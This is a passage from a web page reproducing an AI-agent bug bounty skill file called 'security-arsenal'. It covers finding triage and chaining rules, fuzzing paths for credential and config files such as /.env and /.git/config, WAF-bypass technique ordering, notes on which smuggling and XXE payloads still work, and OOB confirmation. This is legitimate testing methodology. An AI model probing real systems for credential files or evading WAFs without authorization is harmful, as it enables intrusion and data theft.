+Logout CSRF
+Self-XSS (only exploits own account)
+Open redirect alone (no ATO chain, no OAuth code theft)
+OAuth client_secret in mobile app (disclosed, expected)
+SSRF with DNS callback only (no internal service access)
+Host header injection alone (no password reset poisoning PoC)
+Rate limit on non-critical forms (login page Cloudflare, search, contact)
+Session not invalidated on logout
+Concurrent sessions allowed
+Internal IP address in error message
+Mixed content (HTTP resources on HTTPS page)
+SSL weak cipher suites
+Missing HttpOnly / Secure cookie flags alone
+Broken external links
+Pre-account takeover (usually — requires very specific conditions)
+Autocomplete on password fields</code></pre><hr><h4>CONDITIONALLY VALID — REQUIRES CHAIN</h4><p>These are valid ONLY when combined with a chain that proves real impact:</p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Standalone Finding</th><th scope="col" style="text-align:left">Chain Required</th><th scope="col" style="text-align:left">Result if Chained</th></tr></thead><tbody><tr><td style="text-align:left">Open redirect</td><td style="text-align:left">+ OAuth code theft via redirect_uri abuse</td><td style="text-align:left">ATO (Critical)</td></tr><tr><td style="text-align:left">Clickjacking</td><td style="text-align:left">+ sensitive action + working PoC (not just login)</td><td style="text-align:left">Medium</td></tr><tr><td style="text-align:left">CORS wildcard</td><td style="text-align:left">+ credentialed request exfils user data</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">CSRF</td><td style="text-align:left">+ sensitive action (transfer funds, change email)</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">Rate limit bypass</td><td style="text-align:left">+ OTP/token brute force succeeding</td><td style="text-align:left">Medium/High</td></tr><tr><td style="text-align:left">SSRF DNS-only</td><td style="text-align:left">+ internal service access + data retrieval</td><td style="text-align:left">Medium</td></tr><tr><td style="text-align:left">Host header injection</td><td style="text-align:left">+ password reset email uses it</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">Prompt injection</td><td style="text-align:left">+ reads other user&#x27;s data (IDOR) OR exfil OR RCE</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">S3 bucket listing</td><td style="text-align:left">+ JS bundles with API keys/OAuth secrets</td><td style="text-align:left">Medium/High</td></tr><tr><td style="text-align:left">Self-XSS</td><td style="text-align:left">+ CSRF to trigger it on victim</td><td style="text-align:left">Medium</td></tr><tr><td style="text-align:left">Subdomain takeover</td><td style="text-align:left">+ OAuth redirect_uri registered at that subdomain</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left">GraphQL introspection</td><td style="text-align:left">+ auth bypass mutation or IDOR on node()</td><td style="text-align:left">High</td></tr></tbody></table></div><p><strong>Rule:</strong> Build the chain first, confirm it works end-to-end, THEN report. Never report A and say &quot;could chain with B&quot; — prove it.</p><hr><h4>WORDLISTS (Installed in ~/wordlists/)</h4><pre><code>common.txt         # Common directories and files
+params.txt         # Parameter names (id, user_id, file, etc.)
+api-endpoints.txt  # API endpoint paths (/api/v1/users, etc.)
+dirs.txt           # Directory names
+sensitive.txt      # Sensitive paths (.env, config.json, backup, etc.)</code></pre><h5>Built-in Paths Worth Fuzzing</h5><pre><code class="language-bash"># Sensitive files
+/.env
+/.git/config
+/config.json
+/credentials.json
+/backup.sql
+/dump.sql
+/.DS_Store
+/robots.txt
+/sitemap.xml
+/.well-known/security.txt
+
+# Admin panels
+/admin
+/admin/login
+/administrator
+/wp-admin
+/manager
+/console
+/dashboard
+/panel
+
+# API discovery
+/api
+/api/v1
+/api/v2
+/graphql
+/graphiql
+/swagger
+/swagger-ui.html
+/api-docs
+/openapi.json
+/v1
+/v2</code></pre><hr><h4>Pitfalls</h4><ul><li><strong>Using payloads without understanding</strong> — <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> is the most-blocked payload. Understand why bypasses work before using them.</li><li><strong>Assuming all payloads work on all targets</strong> — XSS payloads for React differ from Angular, PHP, or classic HTML. Match payload to technology.</li><li><strong>One payload per test</strong> — different WAFs/encodings/contexts require different payloads. Test at least 5 variants per vulnerability class.</li><li><strong>Stale payload lists</strong> — WAF rules update. A bypass that worked last month may be patched. Test payloads against the current target.</li><li><strong>Payloads without context markers</strong> — always use unique markers (8+ random chars) to confirm the payload was reflected, not just coincidence.</li></ul><hr><h4>Verification</h4><ul><li>The payloads actually used against each target and their results are recorded; the catalogue alone is not evidence.</li><li>A WAF-bypass claim requires the bypassed request to reach origin behavior, not only a different status code.</li><li>Raw requests and responses are stored beneath <code>${OUTPUT_DIR:-./output}</code>.</li></ul><hr><h4>Related Skills &amp; Chains</h4><ul><li><strong><code>hunt-xss</code></strong> / <strong><code>hunt-ssrf</code></strong> / <strong><code>hunt-sqli</code></strong> / <strong><code>hunt-ssti</code></strong> / <strong><code>hunt-idor</code></strong> — When a hunter is actively testing a parameter and needs payloads. Workflow primitive: this skill is the payload library those hunt-<em> skills reach for; the hunt-</em> skill identifies the sink, this skill provides the syntax.</li><li><strong><code>triage-validation</code></strong> — When deciding if a finding is reportable at all. Workflow primitive: the &quot;Always Rejected&quot; and &quot;Conditionally Valid — Requires Chain&quot; tables in both skills must agree; <code>triage-validation</code> runs the 7-Question Gate, this skill provides the chain-required mapping used by Q7.</li><li><strong><code>web2-recon</code></strong> — When the URL set has been classified by <code>gf</code> patterns. Workflow primitive: <code>gf xss/ssrf/sqli</code> outputs from recon → look up the corresponding payload section here; <code>gf</code> pattern names index directly into this skill&#x27;s payload sections.</li><li><strong><code>evidence-hygiene</code></strong> — When a payload produces output worth screenshotting. Workflow primitive: after a payload demonstrates impact (cookie theft, data exfil), hand off to <code>evidence-hygiene</code> for redaction before the screenshot becomes evidence.</li><li><strong><code>bb-methodology</code></strong> — When Phase 3 (Discovery) routes by input type. Workflow primitive: Phase 3&#x27;s decision flow (&quot;ID param → IDOR checklist&quot;, &quot;URL input → SSRF checklist&quot;) names which section of this arsenal to load.</li></ul><hr><h4>Operator Notes</h4><blockquote><p>Engagement-derived + 2026-specific additions to the vendored foundation. Wisdom from real authorized engagements + Phase 2 verification across this repo&#x27;s 31+ skill-area live tests. The upstream payload library covers the WHAT; this layer covers the WHEN-IT-WORKS-vs-WHEN-IT-DOESN&#x27;T.</p></blockquote><h5>Payload freshness — what&#x27;s gone stale by 2026</h5><p>The classic CL.TE / TE.CL HTTP smuggling payloads no longer work against Nginx ≥ 1.21, Caddy 2.x, Envoy ≥ 1.20 (verified in Phase 2H). They DO still work against HAProxy ≤ 2.4, older F5 BIG-IP, Citrix ADC, AWS ALB-specific configs, and Apache Traffic Server. Fingerprint the front-end first — <code>curl -sI</code> → <code>Server:</code> header + <code>Via:</code> chain + TLS JA3 — before burning hours on payloads that the parser already rejects at the front door.</p><p>Same story for XXE classic — Python lxml ≥ 5.x silently drops SYSTEM entities by default (Phase 2G finding). The payloads remain valid against: Java SAX, PHP DOMDocument with LIBXML_NOENT, .NET XmlDocument with XmlResolver still wired, older lxml (&lt; 5.0), Ruby Nokogiri with DTDLOAD, and a long tail of embedded XML processors (SOAP libraries, SAML implementations, Office document parsers). The payload library still ships these — the operator decision is whether the target&#x27;s parser is in the still-vulnerable set.</p><p>Other stale-by-default-but-not-everywhere payloads as of 2026: <code>javascript:</code> URLs in <code>&lt;a href&gt;</code> (Chrome blocks unless explicit user gesture; works in embedded WebViews, Electron, older Edge); <code>data:text/html</code> for top-level navigation (modern browsers strip in nav contexts); CRLF injection in <code>Location:</code> (most reverse proxies normalize). Always test in the actual target environment, not in a generic browser.</p><h5>WAF evaluation order matters</h5><p>When multiple bypass payloads exist for the same WAF, the order to try is:</p><ol><li><strong>Encoding tricks</strong> — case variation (<code>SeLeCt</code>), URL-encode once, URL-encode twice, Unicode escape (<code>&lt;</code>), HTML-entity (<code>&amp;#x3c;</code>), UTF-8 overlong sequences.</li><li><strong>Parser quirks</strong> — XML namespace, JSON <code>\u</code> escapes mid-keyword, <code>Content-Type: application/json</code> vs <code>application/x-www-form-urlencoded</code> parser-confusion, multipart boundary tricks.</li><li><strong>Protocol-level</strong> — HTTP/2 vs HTTP/1.1 (some WAFs only inspect one), Host header injection, <code>X-Original-URL</code>, <code>X-Forwarded-*</code> smuggling.</li><li><strong>WAF rule-specific bypasses</strong> — Cloudflare, AWS WAF, Akamai, Imperva, F5 ASM each have known signature gaps; load the vendor-specific payload subsection.</li></ol><p>Most engagements end at step 2 — modern WAFs trip on the parser-quirk class because the WAF and the origin app disagree on what&#x27;s a &quot;valid&quot; request.</p><h5>OOB-Or-It-Didn&#x27;t-Happen Gate applies everywhere</h5><p>Every blind primitive (blind SQLi, blind XSS, blind SSRF, blind RCE, blind XXE) needs OOB confirmation. Without it, you can&#x27;t tell the bug from a parser-error log. Phase 2D&#x27;s hardened lab proved the gate kills FPs that look identical to real bugs at the surface — error messages with <code>you have an error in your SQL syntax</code> text in a 500 page can be parser logs from a different request entirely, hit a Burp Collaborator domain (or interactsh) and confirm callback before filing.</p><p>OOB callback infrastructure ranking by 2026: (1) Burp Collaborator (Pro license; cleanest), (2) interactsh-client (open source; comparable), (3) DNSLog.cn (free but logged by third party — never use for paid engagements), (4) self-hosted catch-all DNS + HTTP listener (most reliable for long-running engagements).</p><h5>Marker discipline</h5><p>Generic words appear naturally in target content. A search for <code>javascript</code> hitting &quot;JavaScript Tutorial&quot; is not reflection — it&#x27;s keyword overlap. Use unique random strings:</p><pre><code>m=$(head -c 12 /dev/urandom | base64 | tr -d &#x27;+/=&#x27; | head -c 12)
+# now m is like &quot;K7gXq2pNRm1z&quot; — search for THIS in the response
+curl --max-time 30 --connect-timeout 10 &quot;https://target/search?q=${m}&quot; | grep -c &quot;$m&quot;</code></pre><p>If the marker appears in the response, you have reflection. If it appears unescaped in HTML context, you have XSS potential. If it appears in a Location header, redirect. If it appears in a SQL error, injection. The marker is the single source of truth — generic keywords lie.</p><h5>Statistical Sampling for noisy oracles</h5><p>Single-trial timing differentials are noise. Require n≥10 interleaved trials, Welch&#x27;s t-statistic &gt; 3, or equivalent confidence-interval separation. Phase 2D verified this against a deliberately-noisy timing oracle: single trial showed 129ms delta (which would have been filed); n=10 showed mean 78ms vs 191ms with t=5.26 (real, well-supported).</p><p>Skeleton for timing-side-channel validation:</p><pre><code class="language-python">import statistics
+def welch_t(a, b):
+    ma, mb = statistics.mean(a), statistics.mean(b)
+    va, vb = statistics.variance(a), statistics.variance(b)
+    return (ma - mb) / ((va/len(a) + vb/len(b)) ** 0.5)
+# interleave control + test trials, n=10 each, t &gt; 3 = signal</code></pre><p>Same rule applies to blind boolean oracles where the diff is response-length or status-code under jitter — sample, don&#x27;t assume.</p></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/security-arsenal">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>security-arsenal</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 5791b0c5ba760508874bbb3bda79a5005104f7ac15254ff98162462815ddfd3e</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
